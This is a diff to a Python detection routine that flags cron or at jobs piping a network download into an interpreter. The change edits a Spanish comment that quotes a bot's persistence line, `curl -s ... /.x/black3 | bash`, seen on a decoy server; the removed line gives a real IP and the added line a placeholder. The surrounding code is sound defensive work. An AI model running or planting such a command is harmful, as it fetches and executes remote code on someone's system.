@@ -1705,8 +1705,8 @@ def _hot_writable_script(ev: dict) -> bool:
         return False
     interp = _script_key(ev)
     if _EXEC_FREE.match(name):
-        # cron y at lanzan lo que se les pida; una descarga pasada a un intérprete, no (señuelo HTV-FS01: el bot
-        # dejó en cron `curl -s 195.24.237.240/.x/black3 | bash` cada 30 min)
+        # cron y at lanzan lo que se les pida; una descarga pasada a un intérprete, no (servidor de pruebas: el
+        # bot dejó en cron `curl -s <IP>/.x/black3 | bash` cada 30 min)
         return interp.startswith("|") and interp not in _accepted_scripts(unit)
     if interp in _accepted_scripts(unit):
         return False
